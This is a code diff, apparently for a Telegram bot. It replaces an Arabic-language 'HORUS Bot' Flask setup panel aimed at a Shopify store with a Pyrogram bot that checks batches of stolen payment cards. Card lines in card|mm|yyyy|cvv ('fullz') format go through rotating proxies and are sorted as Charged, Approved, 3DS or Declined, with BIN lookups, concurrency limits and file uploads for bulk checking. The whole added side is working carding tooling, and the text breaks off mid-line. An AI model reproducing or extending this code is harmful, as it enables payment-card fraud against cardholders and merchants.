-        msg = tg_send(token, chat, "🔍 بدء الفحص...")
-        mid = msg["result"]["message_id"] if msg.get("ok") else None
-        t = threading.Thread(target=run_job, args=([text], proxies, cfg.get("target"),
-            token, chat, mid), daemon=True)
-        t.start(); return
+    cc, mm, yy, cvv = card_data
+    if len(yy) == 2: yy = "20" + yy
+    if len(mm) == 1: mm = "0"  + mm
 
-    tg_send(token, chat, "❓ غير مفهوم. /menu للقائمة.", get_kb())
+    fullz       = f"{cc}|{mm}|{yy}|{cvv}"
+    card_expiry = f"{mm}/{yy}"
+    now         = time.time()
+    remaining   = COOLDOWN_SECONDS - (now - user_last_chk.get(user_id, 0))
 
-def bot_loop():
-    cfg = load_cfg()
-    tok = cfg.get("bot_token",""); cid = cfg.get("chat_id","")
-    if not tok:
-        print("⚠️  لا يوجد bot_token في config.json — افتح اللوحة أضفه.")
+    if remaining > 0:
+        await client.send_message(
+            chat_id=message.chat.id,
+            text=f"<b>⏳ Slow down.\nWait <code>{remaining:.1f}s</code> before next check.</b>",
+            parse_mode=ParseMode.HTML,
+            reply_to_message_id=message.id,
+            disable_web_page_preview=True,
+        )
         return
-    print(f"🤖 البوت يعمل... chat_id={cid}")
-    me = tg(tok, "getMe")
-    if me.get("ok"): print(f"✅ البوت: @{me['result']['username']}")
-    tg(tok, "deleteWebhook")
-    offset = 0
-    while not BOT_STOP.is_set():
+
+    user_last_chk[user_id] = time.time()
+    proxy_pool = user_pool
+    first_name = _get_first_name(user_id)
+
+    processing_msg = await client.send_message(
+        chat_id=message.chat.id,
+        text="<b>⏳ Processing...</b>",
+        parse_mode=ParseMode.HTML,
+        reply_to_message_id=message.id,
+        disable_web_page_preview=True,
+    )
+
+    try:
+        start_time = time.time()
+        loop       = asyncio.get_event_loop()
+        raw_status, display_msg, ip, proxy_used = await loop.run_in_executor(
+            executor,
+            lambda: process_card(cc, card_expiry, cvv, proxy_pool=proxy_pool)
+        )
+
+        if _is_dead_proxy(display_msg, ip, proxy_used):
+            await _notify_dead_proxy(client, message.chat.id, user_id, proxy_used, reply_to=message.id)
+            await update_stats(error=1)
+            await processing_msg.edit_text(
+                f"<b>⚠️ Proxy Error\n"
+                f"Proxy: <code>{_proxy_label(proxy_used)}</code>\n"
+                f"Card: <code>{fullz}</code></b>",
+                parse_mode=ParseMode.HTML,
+                disable_web_page_preview=True,
+            )
+            return
+
+        async with aiohttp.ClientSession() as http_session:
+            brand, card_type, level, bank, country_name, flag, _ = await get_bin_details(cc, http_session)
+
+        time_taken = f"{time.time() - start_time:.1f} sec"
+
+        if raw_status == "CHARGED":
+            await update_stats(charged=1)
+            await send_log(client, "Charged 🔥", user_id, first_name)
+        elif raw_status == "APPROVED":
+            await update_stats(approved=1)
+            await send_log(client, "Approved ✅", user_id, first_name)
+        elif raw_status == "3DS":
+            await update_stats(tds=1)
+        elif raw_status == "ERROR":
+            await update_stats(error=1)
+        else:
+            await update_stats(declined=1)
+
+        result = _build_result(
+            raw_status, display_msg, fullz, ip,
+            bank=bank, card_type=card_type, brand=brand, level=level,
+            country_name=country_name, flag=flag,
+            bin_code=cc[:6], extra_label=time_taken,
+        )
+        await processing_msg.edit_text(result, parse_mode=ParseMode.HTML, disable_web_page_preview=True)
+
+    except Exception as e:
+        await update_stats(error=1)
+        await processing_msg.edit_text(
+            f"<b>⚠️ Error: <code>{str(e)}</code></b>",
+            parse_mode=ParseMode.HTML,
+            disable_web_page_preview=True,
+        )
+
+
+@app.on_message(filters.command("mchk") & filters.incoming)
+async def mchk_handler(client: Client, message: Message):
+    user_id = message.from_user.id
+
+    if not is_approved(user_id):
+        await client.send_message(
+            chat_id=message.chat.id,
+            text=NOT_APPROVED_MSG,
+            parse_mode=ParseMode.HTML,
+            reply_to_message_id=message.id,
+            disable_web_page_preview=True,
+        )
+        return
+
+    user_pool = get_user_proxies(user_id)
+
+    if not user_pool:
+        await client.send_message(
+            chat_id=message.chat.id,
+            text=NO_PROXY_MSG,
+            parse_mode=ParseMode.HTML,
+            reply_to_message_id=message.id,
+            disable_web_page_preview=True,
+        )
+        return
+
+    fullz_lines = []
+
+    if message.reply_to_message and message.reply_to_message.text:
+        raw = message.reply_to_message.text
+    else:
+        raw   = message.text or ""
+        lines = raw.split("\n")
+        first = lines[0].strip().split(" ", 1)
+        raw   = first[1] if len(first) > 1 else ""
+        if lines[1:]:
+            raw = raw + "\n" + "\n".join(lines[1:])
+
+    for line in raw.split("\n"):
+        line = line.strip()
+        if not line:
+            continue
+        parsed = await getcards(line)
+        if parsed:
+            cc, mm, yy, cvv = parsed
+            if len(yy) == 2: yy = "20" + yy
+            if len(mm) == 1: mm = "0"  + mm
+            fullz = f"{cc}|{mm}|{yy}|{cvv}"
+            if fullz not in fullz_lines:
+                fullz_lines.append(fullz)
+
+    if not fullz_lines:
+        await client.send_message(
+            chat_id=message.chat.id,
+            text=(
+                "<b>Usage:\n"
+                "<code>/mchk card|mm|yyyy|cvv\n"
+                "card|mm|yyyy|cvv</code>\n"
+                "Max 5 cards per batch.</b>"
+            ),
+            parse_mode=ParseMode.HTML,
+            reply_to_message_id=message.id,
+            disable_web_page_preview=True,
+        )
+        return
+
+    if len(fullz_lines) > MCHK_MAX:
+        fullz_lines = fullz_lines[:MCHK_MAX]
+
+    now       = time.time()
+    remaining = COOLDOWN_SECONDS - (now - user_last_mchk.get(user_id, 0))
+
+    if remaining > 0:
+        await client.send_message(
+            chat_id=message.chat.id,
+            text=f"<b>⏳ Slow down.\nWait <code>{remaining:.1f}s</code> before next batch.</b>",
+            parse_mode=ParseMode.HTML,
+            reply_to_message_id=message.id,
+            disable_web_page_preview=True,
+        )
+        return
+
+    user_last_mchk[user_id] = time.time()
+    proxy_pool = user_pool
+    first_name = _get_first_name(user_id)
+
+    processing_msg = await client.send_message(
+        chat_id=message.chat.id,
+        text=f"<b>⏳ Processing {len(fullz_lines)} card(s)...</b>",
+        parse_mode=ParseMode.HTML,
+        reply_to_message_id=message.id,
+        disable_web_page_preview=True,
+    )
+
+    try:
+        async with aiohttp.ClientSession() as http_session:
+            tasks = [
+                process_single(
+                    fullz, http_session,
+                    client=client,
+                    user_id=user_id,
+                    first_name=first_name,
+                    proxy_pool=proxy_pool,
+                    chat_id=message.chat.id,
+                )
+                for fullz in fullz_lines
+            ]
+            results = await asyncio.gather(*tasks)
+
+        final = "\n━━━━━━━━━━━\n".join(results)
+        await processing_msg.edit_text(final, parse_mode=ParseMode.HTML, disable_web_page_preview=True)
+
+    except Exception as e:
+        await processing_msg.edit_text(
+            f"<b>⚠️ Batch error: <code>{str(e)}</code></b>",
+            parse_mode=ParseMode.HTML,
+            disable_web_page_preview=True,
+        )
+
+
+@app.on_message(filters.document & filters.private & filters.incoming)
+async def txt_handler(client: Client, message: Message):
+    uid = message.from_user.id
+
+    if not is_approved(uid):
+        await message.reply(NOT_APPROVED_MSG, parse_mode=ParseMode.HTML)
+        return
+
+    if active_txt.get(uid):
+        await message.reply("<b>⏳ You already have a process running..!</b>", parse_mode=ParseMode.HTML)
+        return
+
+    doc = message.document
+    if not doc or not (doc.file_name or "").lower().endswith(".txt"):
+        await message.reply("<b>❌ Please send a .txt file.</b>", parse_mode=ParseMode.HTML)
+        return
+
+    user_pool = get_user_proxies(uid)
+    if not user_pool:
+        await message.reply(NO_PROXY_MSG, parse_mode=ParseMode.HTML)
+        return
+
+    path = None
+    try:
+        path  = await message.download()
+        cards = []
+        with open(path, "r", errors="ignore") as f:
+            for line in f:
+                parsed = await getcards(line.strip())
+                if parsed:
+                    cc, mm, yy, cvv = parsed
+                    if len(yy) == 2: yy = "20" + yy
+                    if len(mm) == 1: mm = "0"  + mm
+                    fullz = f"{cc}|{mm}|{yy}|{cvv}"
+                    if fullz not in cards:
+                        cards.append(fullz)
+
+        if not cards:
+            await message.reply("<b>❌ No valid cards found in file.</b>", parse_mode=ParseMode.HTML)
+            return
+
+        pending_txt[uid] = cards
+        await _launch_txt_batch(client, message, cards, uid, proxy_pool=user_pool)
+
+    except Exception:
+        await message.reply("<b>❌ Api Error</b>", parse_mode=ParseMode.HTML)
+    finally:
+        if path and os.path.exists(path):
+            try:
+                os.remove(path)
+            except Exception:
+                pass
+
+
+async def _launch_txt_batch(client: Client, message: Message, cards: list, uid: int, proxy_pool=None):
+    if len(cards) > MAX_CARDS:
+        pending_txt[uid]  = cards
+        pending_pool[uid] = proxy_pool
+        confirm_kb = InlineKeyboardMarkup([[
+            InlineKeyboardButton("▶️ Start",  callback_data=f"txt_start:{uid}"),
+            InlineKeyboardButton("❌ Cancel", callback_data=f"txt_cancel:{uid}"),
+        ]])
+        await client.send_message(
+            chat_id=message.chat.id,
+            text=(
+                f"<b>⚠️ Bot limit is <code>{MAX_CARDS}</code> cards at a time.\n"
+                f"Your file has <code>{len(cards)}</code> cards.\n\n"
+                f"Do you want to process the first {MAX_CARDS} cards?</b>"
+            ),
+            parse_mode=ParseMode.HTML,
+            reply_markup=confirm_kb,
+        )
+        return
+
+    active_txt[uid] = True
+    stop_txt[uid]   = False
+    total           = len(cards)
+    monitor_msg     = await client.send_message(
+        chat_id=message.chat.id,
+        text=(
+            f"<b>Total Checked: 0/{total}\n"
+            f"Last Card: <code>—</code>\n"
+            f"Last Resp: —\n"
+            f"━━━━━━━━━━━━━\n"
+            f"Charged: 0\n"
+            f"Approved: 0\n"
+            f"3DS: 0\n"
+            f"Decline: 0\n"
+            f"Error: 0\n"
+            f"━━━━━━━━━━━━━\n"
+            f"T/t: 0s</b>"
+        ),
+        parse_mode=ParseMode.HTML,
+        reply_markup=stop_kb(uid),
+    )
+    asyncio.create_task(run_txt_batch(
+        client, message, cards, uid, monitor_msg,
+        proxy_pool=proxy_pool,
+        full_cards=cards,
+        limit_reached=False,
+    ))
+
+
+@app.on_callback_query(filters.regex(r"^txt_start:(\d+)$"))
+async def cb_txt_start(client: Client, callback: CallbackQuery):
+    uid     = callback.from_user.id
+    req_uid = int(callback.data.split(":")[1])
+
+    if uid != req_uid:
+        await callback.answer("Not your session.", show_alert=True)
+        return
+
+    cards = pending_txt.pop(uid, None)
+    if not cards:
+        await callback.answer("Session expired.", show_alert=True)
+        return
+
+    proxy_pool = pending_pool.pop(uid, None)
+    if not proxy_pool:
+        proxy_pool = get_user_proxies(uid)
+
+    if not proxy_pool:
+        await callback.answer("No proxies found. Add proxies first.", show_alert=True)
+        return
+
+    full_cards    = cards
+    cards         = cards[:MAX_CARDS]
+    limit_reached = len(full_cards) > MAX_CARDS
+
+    try:
+        await callback.message.delete()
+    except Exception:
+        pass
+
+    active_txt[uid] = True
+    stop_txt[uid]   = False
+    total           = len(cards)
+    monitor_msg     = await client.send_message(
+        chat_id=callback.message.chat.id,
+        text=(
+            f"<b>Total Checked: 0/{total}\n"
+            f"Last Card: <code>—</code>\n"
+            f"Last Resp: —\n"
+            f"━━━━━━━━━━━━━\n"
+            f"Charged: 0\n"
+            f"Approved: 0\n"
+            f"3DS: 0\n"
+            f"Decline: 0\n"
+            f"Error: 0\n"
+            f"━━━━━━━━━━━━━\n"
+            f"T/t: 0s</b>"
+        ),
+        parse_mode=ParseMode.HTML,
+        reply_markup=stop_kb(uid),
+    )
+    await callback.answer("Starting...")
+    asyncio.create_task(run_txt_batch(
+        client, callback.message, cards, uid, monitor_msg,
+        proxy_pool=proxy_pool,
+        full_cards=full_cards,
+        limit_reached=limit_reached,
+    ))
+
+
+@app.on_callback_query(filters.regex(r"^txt_cancel:(\d+)$"))
+async def cb_txt_cancel(client: Client, callback: CallbackQuery):
+    uid     = callback.from_user.id
+    req_uid = int(callback.data.split(":")[1])
+
+    if uid != req_uid:
+        await callback.answer("Not your session.", show_alert=True)
+        return
+
+    pending_txt.pop(uid, None)
+    pending_pool.pop(uid, None)
+    try:
+        await callback.message.delete()
+    except Exception:
+        pass
+    await callback.answer("Cancelled.")
+
+
+@app.on_callback_query(filters.regex(r"^stop_txt:(\d+)$"))
+async def cb_stop_txt(client: Client, callback: CallbackQuery):
+    uid     = callback.from_user.id
+    req_uid = int(callback.data.split(":")[1])
+
+    if uid != req_uid and uid != ADMIN_ID:
+        await callback.answer("Not your session.", show_alert=True)
+        return
+
+    stop_txt[req_uid] = True
+    await callback.answer("⏹ Stopping...!!")
+
+
+async def _send_unchecked(client: Client, chat_id: int, user_id: int,
+                          unchecked: list, limit_reached: bool):
+    if not unchecked:
+        return
+    try:
+        path = os.path.join(SCRIPT_DIR, f"unchecked_{user_id}_{int(time.time())}.txt")
+        with open(path, "w", encoding="utf-8") as f:
+            f.write("\n".join(unchecked))
+        reason = "Limit Reached" if limit_reached else "Stopped"
+        caption = f"""<b>📄 Unchecked Cards ({reason})
+━━━━━━━━━━━━━
+Total: <code>{len(unchecked)}</code></b>"""
+        await client.send_document(chat_id=chat_id, document=path,
+                                   caption=caption, parse_mode=ParseMode.HTML)
         try:
-            r = tg(tok, "getUpdates", timeout=30, offset=offset, allowed_updates=["message","callback_query"])
-            for u in r.get("result", []):
-                offset = u["update_id"] + 1
-                try: handle_update(u, tok, cfg)
-                except Exception as e: print(f"handle err: {e}")
-        except Exception as e:
-            print(f"bot loop err: {e}"); time.sleep(3)
+            os.remove(path)
+        except Exception:
+            pass
+    except Exception as e:
+        print(f"[UNCHECKED] {e}")
 
-def start_bot():
-    global BOT_THREAD
-    if BOT_THREAD and BOT_THREAD.is_alive(): return
-    BOT_THREAD = threading.Thread(target=bot_loop, daemon=True)
-    BOT_THREAD.start()
 
-# ─── Flask ───
-app = Flask(__name__)
+async def _send_error_cards(client: Client, chat_id: int, user_id: int,
+                            error_cards: list):
+    if not error_cards:
+        return
+    try:
+        unique = list(dict.fromkeys(error_cards))
+        path = os.path.join(SCRIPT_DIR, f"errors_{user_id}_{int(time.time())}.txt")
+        with open(path, "w", encoding="utf-8") as f:
+            f.write("\n".join(unique))
+        caption = f"""<b>⚠️ Error Cards — Recheck Recommended
+━━━━━━━━━━━━━
+Total: <code>{len(unique)}</code>
+Send this file back to re-check them.</b>"""
+        await client.send_document(chat_id=chat_id, document=path,
+                                   caption=caption, parse_mode=ParseMode.HTML)
+        try:
+            os.remove(path)
+        except Exception:
+            pass
+    except Exception as e:
+        print(f"[ERROR-CARDS] {e}")
 
-HTML = """<!doctype html><html lang="ar" dir="rtl"><head><meta charset="utf-8">
-<title>HORUS Bot Setup</title>
-<style>
-body{background:#0b0f14;color:#c9d1d9;font-family:system-ui,sans-serif;margin:0;padding:20px}
-.card{background:#111820;border:1px solid #1f2937;border-radius:10px;padding:16px;max-width:700px;margin:0 auto 14px}
-h1{color:#58a6ff;margin:0 0 14px}
-label{display:block;margin:8px 0 4px;color:#8b949e;font-size:13px}
-input{width:100%;background:#0d1117;border:1px solid #30363d;color:#c9d1d9;border-radius:6px;padding:9px;font-family:monospace;font-size:13px}
-button{background:#238636;border:0;color:#fff;border-radius:6px;padding:10px 18px;cursor:pointer;font-weight:600;margin-top:10px}
-.msg{margin-top:8px;color:#58a6ff}
-small{color:#8b949e;font-size:12px}
-</style></head><body>
-<div class="card">
-<h1>🛡️ HORUS Bot Setup</h1>
-<label>Telegram Bot Token</label>
-<input id="tok" placeholder="123456:ABC-DEF..." value="{{tok}}">
-<label>Telegram Chat ID</label>
-<input id="cid" placeholder="123456789" value="{{cid}}">
-<label>Target Shopify Store</label>
-<input id="tgt" value="{{tgt}}">
-<button onclick="save()">💾 حفظ + تشغيل البوت</button>
-<button onclick="test()">📨 اختبار</button>
-<div class="msg" id="msg"></div>
-<hr style="border-color:#1f2937;margin:14px 0">
-<small>بعد الحفظ، ارسل للبوت: <code>/menu</code></small>
-</div>
-<script>
-async function save(){const d=await fetch('/api/config',{method:'POST',headers:{'Content-Type':'application/json'},
-body:JSON.stringify({bot_token:tok.value,chat_id:cid.value,target:tgt.value})});const j=await d.json();
-msg.textContent=j.ok?'✅ تم الحفظ وتشغيل البوت. ارجع لتلجرام.':'❌ '+j.error}
-async function test(){const d=await fetch('/api/test',{method:'POST',headers:{'Content-Type':'application/json'},
-body:JSON.stringify({bot_token:tok.value,chat_id:cid.value})});const j=await d.json();
-msg.textContent=j.ok?'✅ وصلت الرسالة.':'❌ '+(j.error||'failed')}
-</script></body></html>"""
 
-@app.route("/")
-def index():
-    c = load_cfg()
-    return render_template_string(HTML, tok=c.get("bot_token",""), cid=c.get("chat_id",""), tgt=c.get("target","https://obliphica.com"))
+async def run_txt_batch(
+    client: Client,
+    message: Message,
+    cards: list,
+    uid: int,
+    monitor_msg: Message,
+    proxy_pool=None,
+    full_cards: list = None,
+    limit_reached: bool = False,
+):
+    if full_cards is None:
+        full_cards = cards
+    local_executor = ThreadPoolExecutor(max_workers=5)
+    loop           = asyncio.get_event_loop()
+    total          = len(cards)
+    counters       = {
+        "charged": 0, "approved": 0, "tds": 0, "declined": 0, "error": 0,
+        "checked": 0, "last_resp": "—", "last_card": "—",
+    }
+    error_cards: list = []
+    start_time = time.time()
+    cnt_lock   = asyncio.Lock()
+    sem        = asyncio.Semaphore(5)
+    user_name  = _get_first_name(uid)
 
-@app.route("/api/config", methods=["POST"])
-def api_cfg():
-    d = request.get_json(force=True) or {}
-    c = load_cfg()
-    c.update({"bot_token":d.get("bot_token","").strip(),
-              "chat_id":d.get("chat_id","").strip(),
-              "target":d.get("target","").strip() or "https://obliphica.com"})
-    save_cfg(c)
-    start_bot()
-    return jsonify({"ok":True})
+    def monitor_text() -> str:
+        elapsed = format_elapsed(time.time() - start_time)
+        return (
+            f"<b>Total Checked: {counters['checked']}/{total}\n"
+            f"Last Card: <code>{counters['last_card']}</code>\n"
+            f"Last Resp: {counters['last_resp']}\n"
+            f"━━━━━━━━━━━━━\n"
+            f"Charged: {counters['charged']}\n"
+            f"Approved: {counters['approved']}\n"
+            f"3DS: {counters['tds']}\n"
+            f"Decline: {counters['declined']}\n"
+            f"Error: {counters['error']}\n"
+            f"━━━━━━━━━━━━━\n"
+            f"T/t: {elapsed}</b>"
+        )
 
-@app.route("/api/test", methods=["POST"])
-def api_test():
-    d = request.get_json(force=True) or {}
-    r = tg_send(d.get("bot_token",""), d.get("chat_id",""), "✅ اختبار من HORUS Bot")
-    return jsonify({"ok": r.get("ok",False), "error": r.get("description","")})
+    async def update_monitor():
+        try:
+            await monitor_msg.edit_text(
+                monitor_text(),
+                parse_mode=ParseMode.HTML,
+                reply_markup=stop_kb(uid),
+                disable_web_page_preview=True,
+            )
+        except Exception:
+            pass
 
-if __name__ == "__main__":
-    print("🛡️  لوحة الإعداد → http://0.0.0.0:8080")
-    start_bot()
-    app.run(host="0.0.0.0", port=8080, debug=False, threaded=True)
+    async def process_one(fullz: str):
+        parts = fullz.split("|")
+        if len(parts) != 4:
+            async with cnt_lock:
+                counters["checked"]   += 1
+                counters["error"]     += 1
+                counters["last_resp"]  = "Bad Format"
+                counters["last_card"]  = fullz
+                error_cards.append(fullz)
+            await update_stats(error=1)
+            await update_monitor()
+            return
+
+        cc, mm, yyy, cvv = parts
+        if len(yyy) == 2:
+            yyy = "20" + yyy
+        card_expiry = f"{mm}/{yyy}"
+
+        try:
+            async with sem:
+                t0 = time.time()
+                raw_status, display_msg, ip, proxy_used = await loop.run_in_executor(
+                    local_executor,
+                    lambda c=cc, e=card_expiry, v=cvv: process_card(c, e, v, proxy_pool=proxy_pool)
+                )
+                taken = f"{time.time() - t0:.1f}s"
+
+            if _is_dead_proxy(display_msg, ip, proxy_used):
+                await _notify_dead_proxy(client, message.chat.id, uid, proxy_used)
+                async with cnt_lock:
+                    counters["checked"]   += 1
+                    counters["error"]     += 1
+                    counters["last_resp"]  = "Proxy Dead"
+                    counters["last_card"]  = fullz
+                    error_cards.append(fullz)
+                await update_stats(error=1)
+                await update_monitor()
+                return
+
+            if raw_status == "CHARGED":
+                async with cnt_lock:
+                    counters["checked"]   += 1
+                    counters["charged"]   += 1
+                    counters["last_resp"]  = "Charged 🔥"
+                    counters["last_card"]  = fullz
+                await update_stats(charged=1)
+                async with aiohttp.ClientSession() as hs:
+                    brand, card_type, level, bank, country_name, flag, _ = await get_bin_d
